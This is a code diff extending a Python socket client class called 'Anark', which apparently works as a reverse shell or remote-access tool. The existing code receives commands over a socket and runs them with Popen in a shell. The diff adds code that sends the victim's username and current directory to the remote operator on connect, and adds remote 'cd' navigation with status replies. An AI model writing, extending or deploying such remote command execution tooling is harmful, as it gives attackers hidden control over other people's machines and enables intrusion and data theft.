@@ -3,6 +3,9 @@ from time import sleep
 import pickle
 import struct
 from subprocess import Popen, PIPE
+import re
+import os
+import getpass
 
 
 class Anark:
@@ -38,6 +41,10 @@ class Anark:
         self.sock.send(data)
 
     def shell(self):
+        user = getpass.getuser()
+        directory = os.getcwd()
+        self.sock.send(f"{user}-{directory}".encode('utf-8'))
+
         while True:
             try:
                 request = self.sock.recv(self.chunk).decode('utf-8')
@@ -48,6 +55,15 @@ class Anark:
 
             if request == "q":
                 break
+
+            elif re.match(r"^cd\s*[\w\d\W]+$", request):
+                path = re.match(r"^cd\s*([\w\d\W]+)$", request).group(1)
+                if os.path.isdir(path):
+                    os.chdir(path)
+                    self.sock.send(f"0{os.getcwd()}".encode('utf-8'))
+
+                else:
+                    self.sock.send(f"1Path \"{path}\" not found".encode('utf-8'))
 
             else:
                 out = Popen(request, shell=PIPE, stdin=PIPE, stdout=PIPE,
